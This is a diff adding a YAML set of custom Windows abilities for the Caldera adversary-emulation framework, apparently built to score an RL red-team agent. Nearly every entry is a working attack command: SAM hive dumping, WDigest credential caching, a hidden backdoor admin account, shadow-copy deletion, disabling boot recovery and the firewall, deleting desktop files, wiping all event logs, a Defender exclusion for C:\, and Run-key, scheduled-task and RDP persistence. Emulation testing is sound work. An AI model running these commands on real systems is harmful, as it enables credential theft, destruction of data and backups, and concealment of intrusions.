@@ -1,0 +1,456 @@
+# RED_AGENT — Custom Windows Abilities
+# Taktik: credential-access, privilege-escalation, execution,
+#          lateral-movement, impact, defense-evasion, collection, persistence
+# Import ke Caldera: Abilities → Upload YAML
+# Semua command menggunakan cmd (psh sebagai alternatif) — tanpa payload eksternal.
+# Teknik dipilih agar bisa dinilai oleh RL (lihat red/caldera/mapping.py).
+
+# ─── CREDENTIAL ACCESS ────────────────────────────────────────────────────────
+
+- id: b345f9da-68db-41f8-81d1-e896a43daa3a
+  name: List stored credentials (cmdkey)
+  description: Lists credentials stored in Windows Credential Manager
+  tactic: credential-access
+  technique:
+    attack_id: T1555.004
+    name: Credentials from Password Stores - Windows Credential Manager
+  platforms:
+    windows:
+      cmd:
+        command: cmdkey /list
+      psh:
+        command: cmdkey /list
+
+- id: b0b3bb33-6e1d-40fb-848a-d171d716d20c
+  name: Dump SAM hive via reg save
+  description: Saves the SAM registry hive to disk for offline credential extraction
+  tactic: credential-access
+  technique:
+    attack_id: T1003.002
+    name: OS Credential Dumping - Security Account Manager
+  platforms:
+    windows:
+      cmd:
+        command: reg save HKLM\SAM C:\Windows\Temp\s.sav /y && reg save HKLM\SYSTEM C:\Windows\Temp\sys.sav /y && echo saved
+
+- id: 561f1ba7-c1f7-4a30-bae3-472d3d92f88d
+  name: Search for password files on disk
+  description: Recursively searches for files with password-related names on the C drive
+  tactic: credential-access
+  technique:
+    attack_id: T1552.001
+    name: Unsecured Credentials - Credentials in Files
+  platforms:
+    windows:
+      cmd:
+        command: dir C:\Users /s /b 2>nul | findstr /i "password pass cred secret.txt login.txt"
+      psh:
+        command: Get-ChildItem C:\Users -Recurse -ErrorAction SilentlyContinue | Where-Object {$_.Name -match 'pass|cred|secret|login'} | Select-Object FullName
+
+- id: aba7912a-09fb-4332-b75a-9f134481d677
+  name: Check registry for stored credentials
+  description: Queries HKCU and HKLM for credential-related registry keys
+  tactic: credential-access
+  technique:
+    attack_id: T1552.002
+    name: Unsecured Credentials - Credentials in Registry
+  platforms:
+    windows:
+      cmd:
+        command: reg query HKCU /f password /t REG_SZ /s 2>nul | head -40
+      psh:
+        command: reg query HKCU /f password /t REG_SZ /s 2>&1 | Select-Object -First 40
+
+- id: 7b00527d-291a-4f3f-bb70-3ae8876f37b7
+  name: Find SSH private keys
+  description: Searches for SSH private key files in user profiles
+  tactic: credential-access
+  technique:
+    attack_id: T1552.004
+    name: Unsecured Credentials - Private Keys
+  platforms:
+    windows:
+      cmd:
+        command: dir C:\Users /s /b 2>nul | findstr /i "id_rsa id_ecdsa id_ed25519 .pem .key"
+      psh:
+        command: Get-ChildItem C:\Users -Recurse -ErrorAction SilentlyContinue -Include "id_rsa","id_ecdsa","*.pem","*.key" | Select-Object FullName
+
+- id: 2d1bd00d-323f-4e4d-9f9f-b9211b80197f
+  name: Dump WDigest credentials via registry
+  description: Enables WDigest plaintext credential caching for future LSASS dumps
+  tactic: credential-access
+  technique:
+    attack_id: T1003.001
+    name: OS Credential Dumping - LSASS Memory
+  platforms:
+    windows:
+      cmd:
+        command: reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f && echo WDigest enabled
+
+# ─── PRIVILEGE ESCALATION ─────────────────────────────────────────────────────
+
+- id: 22290cd4-6b40-423f-afe6-d942b8019d59
+  name: Check AlwaysInstallElevated registry key
+  description: Checks if MSI packages always install with elevated privileges (privesc vector)
+  tactic: privilege-escalation
+  technique:
+    attack_id: T1548.002
+    name: Abuse Elevation Control Mechanism - Bypass User Access Control
+  platforms:
+    windows:
+      cmd:
+        command: reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2>nul & reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2>nul
+
+- id: cd47a379-656f-4815-9146-b87fd518ae33
+  name: List weak service binary permissions
+  description: Finds services with binaries writable by non-admin users
+  tactic: privilege-escalation
+  technique:
+    attack_id: T1574.010
+    name: Hijack Execution Flow - Services File Permissions Weakness
+  platforms:
+    windows:
+      cmd:
+        command: wmic service get name,pathname,startmode 2>nul | findstr /i "auto" | findstr /v "system32"
+      psh:
+        command: Get-WmiObject win32_service | Where-Object {$_.PathName -notmatch 'system32' -and $_.StartMode -eq 'Auto'} | Select-Object Name,PathName
+
+- id: 37f2fdee-1276-4964-9822-27cc3c05cca9
+  name: Check current user privileges (whoami /priv)
+  description: Displays all privilege tokens for the current process
+  tactic: privilege-escalation
+  technique:
+    attack_id: T1134
+    name: Access Token Manipulation
+  platforms:
+    windows:
+      cmd:
+        command: whoami /priv
+      psh:
+        command: whoami /priv
+
+- id: d995aaad-4577-40f8-bfbe-cd9b50a5dd20
+  name: Add current user to local Administrators group
+  description: Attempts to add the current user to the local Administrators group
+  tactic: privilege-escalation
+  technique:
+    attack_id: T1098
+    name: Account Manipulation
+  platforms:
+    windows:
+      cmd:
+        command: net localgroup administrators %USERNAME% /add && echo added
+
+- id: 9ffa7302-ddb8-4ad1-a640-1a13266d86b0
+  name: Create backdoor admin account
+  description: Creates a hidden local administrator account for persistent access
+  tactic: privilege-escalation
+  technique:
+    attack_id: T1136.001
+    name: Create Account - Local Account
+  platforms:
+    windows:
+      cmd:
+        command: net user svc$ P@ssw0rd1! /add /active:yes && net localgroup administrators svc$ /add && echo account created
+
+# ─── EXECUTION ────────────────────────────────────────────────────────────────
+
+- id: 18d07349-aff9-453e-867b-382afbba224f
+  name: Execute command via WMI
+  description: Uses WMI to spawn a command — bypasses direct shell restrictions
+  tactic: execution
+  technique:
+    attack_id: T1047
+    name: Windows Management Instrumentation
+  platforms:
+    windows:
+      cmd:
+        command: wmic process call create "cmd.exe /c whoami > C:\Windows\Temp\wmi_out.txt" && timeout 2 && type C:\Windows\Temp\wmi_out.txt
+
+- id: 4821b9b1-d461-4d7d-8cdd-ce10644f884b
+  name: Execute via scheduled task (one-shot)
+  description: Creates a scheduled task that runs immediately then deletes itself
+  tactic: execution
+  technique:
+    attack_id: T1053.005
+    name: Scheduled Task/Job - Scheduled Task
+  platforms:
+    windows:
+      cmd:
+        command: schtasks /create /tn redtask /tr "cmd.exe /c whoami > C:\Windows\Temp\sttask.txt" /sc once /st 00:00 /f && schtasks /run /tn redtask && timeout 3 && type C:\Windows\Temp\sttask.txt & schtasks /delete /tn redtask /f
+
+- id: ffde879c-2d7b-4ac6-a270-15e9e5f34db9
+  name: Run command via mshta LOLBin
+  description: Uses mshta.exe (legitimate binary) to execute a VBScript command
+  tactic: execution
+  technique:
+    attack_id: T1218.005
+    name: System Binary Proxy Execution - Mshta
+  platforms:
+    windows:
+      cmd:
+        command: mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""cmd /c whoami > C:\Windows\Temp\mshta_out.txt"",0:close") && timeout 2 && type C:\Windows\Temp\mshta_out.txt
+
+- id: 04ac0d24-ef46-498e-b194-d41e34268795
+  name: Run command via certutil (LOLBin)
+  description: Uses certutil to decode and run a base64-encoded command
+  tactic: execution
+  technique:
+    attack_id: T1218
+    name: System Binary Proxy Execution
+  platforms:
+    windows:
+      cmd:
+        command: echo d2hvYW1p > C:\Windows\Temp\b64.txt && certutil -decode C:\Windows\Temp\b64.txt C:\Windows\Temp\cmd.txt && type C:\Windows\Temp\cmd.txt
+
+# ─── LATERAL MOVEMENT ─────────────────────────────────────────────────────────
+
+- id: 5354ab9f-6ce9-46e1-8182-c7645aea7fe7
+  name: Enumerate network shares on discovered hosts
+  description: Lists SMB shares on hosts found in ARP cache
+  tactic: lateral-movement
+  technique:
+    attack_id: T1135
+    name: Network Share Discovery
+  platforms:
+    windows:
+      cmd:
+        command: for /f "tokens=1" %h in ('arp -a ^| findstr /v "Interface\|---" ^| findstr "[0-9]"') do net view \\%h 2>nul
+
+- id: 6a94d2f3-f848-40a0-8dae-01ae747097f8
+  name: Pass credentials via net use (SMB access)
+  description: Attempts to mount a remote C$ share using discovered credentials
+  tactic: lateral-movement
+  technique:
+    attack_id: T1021.002
+    name: Remote Services - SMB/Windows Admin Shares
+  platforms:
+    windows:
+      cmd:
+        command: net use \\#{remote.host.ip}\C$ /user:#{domain.user.name} #{domain.user.password} 2>nul && echo connected && dir \\#{remote.host.ip}\C$\Users
+
+- id: abd4cfc8-cf66-40c8-b197-31b6d064c6a4
+  name: Remote command via WMI to lateral host
+  description: Uses WMI to execute a command on a remote host with captured credentials
+  tactic: lateral-movement
+  technique:
+    attack_id: T1047
+    name: Windows Management Instrumentation
+  platforms:
+    windows:
+      cmd:
+        command: wmic /node:#{remote.host.ip} /user:#{domain.user.name} /password:#{domain.user.password} process call create "cmd.exe /c whoami" 2>nul
+
+# ─── IMPACT ───────────────────────────────────────────────────────────────────
+
+- id: 1411c1e2-1821-4b08-a57c-849e034c6106
+  name: Delete Volume Shadow Copies (VSS)
+  description: Removes all shadow copies to prevent backup recovery
+  tactic: impact
+  technique:
+    attack_id: T1490
+    name: Inhibit System Recovery
+  platforms:
+    windows:
+      cmd:
+        command: vssadmin delete shadows /all /quiet && echo shadows deleted
+
+- id: a06ae277-7cb1-498e-9a56-582d3b59c7ee
+  name: Turn off Windows boot recovery via bcdedit
+  description: Disables automatic repair and boot recovery options
+  tactic: impact
+  technique:
+    attack_id: T1490
+    name: Inhibit System Recovery
+  platforms:
+    windows:
+      cmd:
+        command: bcdedit /set {default} recoveryenabled No && bcdedit /set {default} bootstatuspolicy ignoreallfailures && echo recovery disabled
+
+- id: 793a2189-91b1-4091-9515-d3a5f2edde19
+  name: Stop Windows Update service
+  description: Stops and disables Windows Update to prevent patching
+  tactic: impact
+  technique:
+    attack_id: T1489
+    name: Service Stop
+  platforms:
+    windows:
+      cmd:
+        command: net stop wuauserv && sc config wuauserv start= disabled && echo windows update stopped
+
+- id: 23d25f01-dbc2-4261-bbec-40f80c8cd145
+  name: Stop Windows host-based filtering service
+  description: Stops the Windows Firewall service (MpsSvc)
+  tactic: impact
+  technique:
+    attack_id: T1489
+    name: Service Stop
+  platforms:
+    windows:
+      cmd:
+        command: net stop MpsSvc && echo firewall stopped
+
+- id: 7b49eef4-5e4f-4738-b588-f398f21ba1ce
+  name: Delete user desktop files
+  description: Deletes files on the current user desktop to cause data loss
+  tactic: impact
+  technique:
+    attack_id: T1485
+    name: Data Destruction
+  platforms:
+    windows:
+      cmd:
+        command: del /f /q %USERPROFILE%\Desktop\*.* 2>nul && echo desktop cleared
+
+- id: a0f29192-3442-4af9-a3a4-01bfeb72e9bb
+  name: Encrypt a file using certutil (simulate ransomware)
+  description: Uses certutil to base64-encode a file, simulating encryption
+  tactic: impact
+  technique:
+    attack_id: T1486
+    name: Data Encrypted for Impact
+  platforms:
+    windows:
+      cmd:
+        command: certutil -encode %USERPROFILE%\Desktop\test.txt %USERPROFILE%\Desktop\test.txt.enc 2>nul && echo file encoded
+
+# ─── DEFENSE EVASION ──────────────────────────────────────────────────────────
+
+- id: ac1800ad-30b4-4ba4-a0ba-7e69f6f1f444
+  name: Wipe all Windows event logs
+  description: Clears System, Security, and Application event logs to remove evidence
+  tactic: defense-evasion
+  technique:
+    attack_id: T1070.001
+    name: Indicator Removal - Clear Windows Event Logs
+  platforms:
+    windows:
+      cmd:
+        command: for /f "tokens=*" %L in ('wevtutil el') do wevtutil cl "%L" 2>nul
+      psh:
+        command: Get-EventLog -List | ForEach-Object { Clear-EventLog -LogName $_.Log -ErrorAction SilentlyContinue }; Write-Host "Logs cleared"
+
+- id: 7cebe3a9-e8a0-4bc5-a5cf-3ee794d64d40
+  name: Hide a file using attrib
+  description: Sets hidden and system attributes on a file to conceal it
+  tactic: defense-evasion
+  technique:
+    attack_id: T1564.001
+    name: Hide Artifacts - Hidden Files and Directories
+  platforms:
+    windows:
+      cmd:
+        command: attrib +h +s C:\Windows\Temp\s.sav 2>nul && echo file hidden
+
+- id: fb2ea997-d40f-4dca-9174-5a222f4a53b0
+  name: Add AV path exclusion via PowerShell
+  description: Adds C drive as an exclusion path in Windows Defender
+  tactic: defense-evasion
+  technique:
+    attack_id: T1562.001
+    name: Impair Defenses - Disable or Modify Tools
+  platforms:
+    windows:
+      psh:
+        command: Add-MpPreference -ExclusionPath "C:\" -ErrorAction SilentlyContinue; Write-Host "exclusion added"
+
+- id: 858291f1-83c3-4824-9088-aae723e9eb8a
+  name: Copy cmd as svchost in Temp to blend in
+  description: Copies cmd.exe as svchost.exe in Temp to blend in
+  tactic: defense-evasion
+  technique:
+    attack_id: T1036.005
+    name: Masquerading - Match Legitimate Name or Location
+  platforms:
+    windows:
+      cmd:
+        command: copy C:\Windows\System32\cmd.exe C:\Windows\Temp\svchost.exe /y && echo copied
+
+- id: 11b20fe8-b920-49d6-8485-9fa6270f873e
+  name: Modify registry for persistence and evasion
+  description: Writes a Run key entry in HKCU to execute payload on user logon
+  tactic: defense-evasion
+  technique:
+    attack_id: T1112
+    name: Modify Registry
+  platforms:
+    windows:
+      cmd:
+        command: reg add HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v svc /t REG_SZ /d "cmd.exe /c whoami > C:\Windows\Temp\log.txt" /f && echo run key added
+
+# ─── COLLECTION ───────────────────────────────────────────────────────────────
+
+- id: 1bf08a1c-ed64-4221-b68d-a031267a0f70
+  name: Collect sensitive documents to staging folder
+  description: Copies .docx .xlsx .pdf .txt files from user profile to a staging folder
+  tactic: collection
+  technique:
+    attack_id: T1074.001
+    name: Data Staged - Local Data Staging
+  platforms:
+    windows:
+      cmd:
+        command: mkdir C:\Windows\Temp\stage 2>nul && for /R C:\Users %f in (*.docx *.xlsx *.pdf *.txt *.csv) do copy "%f" C:\Windows\Temp\stage\ 2>nul && dir C:\Windows\Temp\stage
+
+- id: c8bd7c11-c88c-4d98-a4f4-8a2a4bee9762
+  name: Export browser saved passwords path check
+  description: Locates Chrome and Edge login data files for credential extraction
+  tactic: collection
+  technique:
+    attack_id: T1555.003
+    name: Credentials from Password Stores - Credentials from Web Browsers
+  platforms:
+    windows:
+      cmd:
+        command: dir "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data" 2>nul & dir "%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data" 2>nul
+
+- id: d32db2c5-7225-47a0-99f7-dd78cf37fbf1
+  name: Collect environment variables and system info
+  description: Dumps environment variables and system configuration to a file
+  tactic: collection
+  technique:
+    attack_id: T1119
+    name: Automated Collection
+  platforms:
+    windows:
+      cmd:
+        command: set > C:\Windows\Temp\env.txt && systeminfo >> C:\Windows\Temp\env.txt && echo collected && type C:\Windows\Temp\env.txt
+
+# ─── PERSISTENCE ──────────────────────────────────────────────────────────────
+
+- id: 189cfff6-c696-4567-8704-e7901c2e6ab4
+  name: Persist via scheduled task (hourly)
+  description: Creates a scheduled task that runs every hour for persistent execution
+  tactic: persistence
+  technique:
+    attack_id: T1053.005
+    name: Scheduled Task/Job - Scheduled Task
+  platforms:
+    windows:
+      cmd:
+        command: schtasks /create /tn WindowsHealthTask /tr "cmd.exe /c whoami > C:\Windows\Temp\persist.txt" /sc hourly /f && echo task created
+
+- id: 1d59353d-6012-4a08-afa5-c93f4611da45
+  name: Persist via registry Run key (HKLM)
+  description: Adds a system-wide Run key entry in HKLM for boot-time persistence
+  tactic: persistence
+  technique:
+    attack_id: T1547.001
+    name: Boot or Logon Autostart Execution - Registry Run Keys
+  platforms:
+    windows:
+      cmd:
+        command: reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v WindowsHealthSvc /t REG_SZ /d "cmd.exe /c whoami > C:\Windows\Temp\boot.txt" /f && echo hklm run key added
+
+- id: 8297ff17-dee3-44ca-9883-c1fb36e75a5d
+  name: Enable Remote Desktop (RDP)
+  description: Enables RDP and adds a firewall rule to allow inbound connections
+  tactic: persistence
+  technique:
+    attack_id: T1543.003
+    name: Create or Modify System Process - Windows Service
+  platforms:
+    windows:
+      cmd:
+        command: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f && netsh advfirewall firewall add rule name="RDP" protocol=TCP dir=in localport=3389 action=allow && echo RDP enabled
